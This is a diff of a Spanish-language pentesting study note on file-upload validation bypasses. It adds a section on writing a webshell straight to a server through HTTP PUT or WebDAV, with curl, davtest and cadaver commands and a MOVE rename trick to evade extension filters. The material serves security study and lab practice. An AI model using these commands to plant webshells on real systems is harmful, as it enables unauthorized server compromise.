@@ -14,7 +14,21 @@ tags:
 > Cada capa de validación tiene su bypass; se prueban en orden hasta que uno pasa. Criterio en [[File upload - bypass de validación]]; decisión y árbol en [[MOC - File upload]]. La webshell que subís, en [[Webshells - matriz de referencia]]. Labs resueltos de cada capa en [[@portswigger-file-upload-labs]].
 
 ## Por dónde empezar
-En orden, de la capa más débil a la más dura: **extensión (negra → blanca) → `Content-Type` → magic bytes → polyglot**. En paralelo, si el nombre no se sanitiza, **path traversal** elige dónde cae. Si el archivo sube pero no ejecuta, el combo es [[LFI - inclusión local]]. Si sube y ejecuta pero un escaneo lo borra después, no es un bypass: es una race de recurso transitorio → [[Race - subestado oculto]] (ruta por [[MOC - Race conditions]]).
+Antes del formulario: si `OPTIONS` lista `PUT` en `Allow:`, se escribe el archivo directo sin pasar por ninguna validación → § método HTTP escribible. Si hay formulario, atacar las capas en orden, de la más débil a la más dura: **extensión (negra → blanca) → `Content-Type` → magic bytes → polyglot**. En paralelo, si el nombre no se sanitiza, **path traversal** elige dónde cae. Si el archivo sube pero no ejecuta, el combo es [[LFI - inclusión local]]. Si sube y ejecuta pero un escaneo lo borra después, no es un bypass: es una race de recurso transitorio → [[Race - subestado oculto]] (ruta por [[MOC - Race conditions]]).
+
+## Método HTTP escribible — PUT / WebDAV
+
+No es un bypass de validación: no hay formulario. El server acepta escritura por HTTP y se escribe el webshell directo. El verbo también se abusa para saltar control de acceso ([[Control de acceso bypass - matriz de referencia]]); acá el objetivo es **escribir y ejecutar**. Enumerar métodos es parte de [[MOC - Reconocimiento web]].
+
+| Paso | Comando | Qué indica |
+|---|---|---|
+| Enumerar métodos | `curl -i -X OPTIONS http://host/` | `Allow:`/`Public:` con `PUT`, `DELETE`, `MOVE`, `PROPFIND` → PUT o WebDAV habilitado |
+| Escribir archivo | `curl -X PUT http://host/shell.php -d @shell.php` | `201 Created` → subido; pedirlo para ejecutar |
+| Escribir (alt) | `curl -T shell.php http://host/shell.php` | Ídem con `-T` |
+| Auditar WebDAV | `davtest -url http://host/` | Qué extensiones acepta y cuáles **ejecuta** |
+| Sesión interactiva | `cadaver http://host/` → `put shell.php` | Cliente WebDAV |
+
+Si `PUT` sube pero bloquea la extensión ejecutable, subir como permitida y renombrar con `MOVE` (WebDAV), o encadenar con las capas de abajo. El payload es el mismo [[Webshell]] → [[Webshells - matriz de referencia]].
 
 ## Extensión — lista negra
 `shell.php` bloqueado. Alternativas que el server igual ejecuta como PHP:
